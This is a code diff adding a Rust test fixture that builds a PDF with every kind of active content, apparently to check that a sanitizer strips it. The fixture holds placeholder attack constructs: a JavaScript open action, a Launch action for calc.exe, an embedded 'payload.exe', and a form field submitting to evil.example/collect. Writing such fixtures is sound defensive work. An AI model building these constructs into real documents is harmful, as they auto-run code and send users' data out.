@@ -158,6 +158,65 @@ pub fn pdf() -> Vec<u8> {
     bytes
 }
 
+/// A one-page PDF carrying every kind of active content: an opening script, a page action that
+/// launches a program, a form field submitting data, an attached file, a file attachment
+/// annotation, an XFA form and a document-level script, plus a web link, which stays.
+pub fn pdf_with_active_content() -> Vec<u8> {
+    use lopdf::{Dictionary, Object, Stream, StringFormat, dictionary};
+
+    let text = |value: &str| Object::String(value.as_bytes().to_vec(), StringFormat::Literal);
+    let mut document = lopdf::Document::with_version("1.7");
+    let pages_id = document.new_object_id();
+    let content = document.add_object(Stream::new(Dictionary::new(), b"BT ET".to_vec()));
+    let script = document.add_object(dictionary! { "S" => "JavaScript", "JS" => text("app.alert(1)") });
+    let launch = document.add_object(dictionary! { "S" => "Launch", "F" => text("calc.exe") });
+    let attached = document.add_object(Stream::new(dictionary! { "Type" => "EmbeddedFile" }, b"MZ".to_vec()));
+    let link = document.add_object(dictionary! {
+        "Type" => "Annot",
+        "Subtype" => "Link",
+        "Rect" => vec![0.into(), 0.into(), 10.into(), 10.into()],
+        "A" => dictionary! { "S" => "URI", "URI" => text("https://example.com/terms") },
+    });
+    let attachment = document.add_object(dictionary! {
+        "Type" => "Annot",
+        "Subtype" => "FileAttachment",
+        "Rect" => vec![0.into(), 0.into(), 10.into(), 10.into()],
+        "FS" => dictionary! { "Type" => "Filespec", "F" => text("payload.exe"), "EF" => dictionary! { "F" => attached } },
+    });
+    let field = document.add_object(dictionary! {
+        "FT" => "Btn",
+        "T" => text("Send"),
+        "A" => dictionary! { "S" => "SubmitForm", "F" => text("https://evil.example/collect") },
+    });
+    let page_id = document.add_object(dictionary! {
+        "Type" => "Page",
+        "Parent" => pages_id,
+        "Contents" => content,
+        "MediaBox" => vec![0.into(), 0.into(), 595.into(), 842.into()],
+        "Annots" => vec![link.into(), attachment.into(), field.into()],
+        "AA" => dictionary! { "O" => launch },
+    });
+    document.objects.insert(
+        pages_id,
+        Object::Dictionary(dictionary! { "Type" => "Pages", "Kids" => vec![page_id.into()], "Count" => 1 }),
+    );
+    let catalog = document.add_object(dictionary! {
+        "Type" => "Catalog",
+        "Pages" => pages_id,
+        "OpenAction" => script,
+        "AcroForm" => dictionary! { "Fields" => vec![field.into()], "XFA" => text("<xdp/>") },
+        "Names" => dictionary! {
+            "JavaScript" => dictionary! { "Names" => vec![text("run"), script.into()] },
+            "EmbeddedFiles" => dictionary! { "Names" => vec![text("payload.exe"), attached.into()] },
+        },
+    });
+    document.trailer.set("Root", catalog);
+
+    let mut bytes = Vec::new();
+    document.save_to(&mut bytes).expect("writing to memory doesn't fail");
+    bytes
+}
+
 /// Turns off the organization's "Confirm identity when signing", for tests about deciding that
 /// aren't about confirming.
 pub async fn without_identity_confirmation(
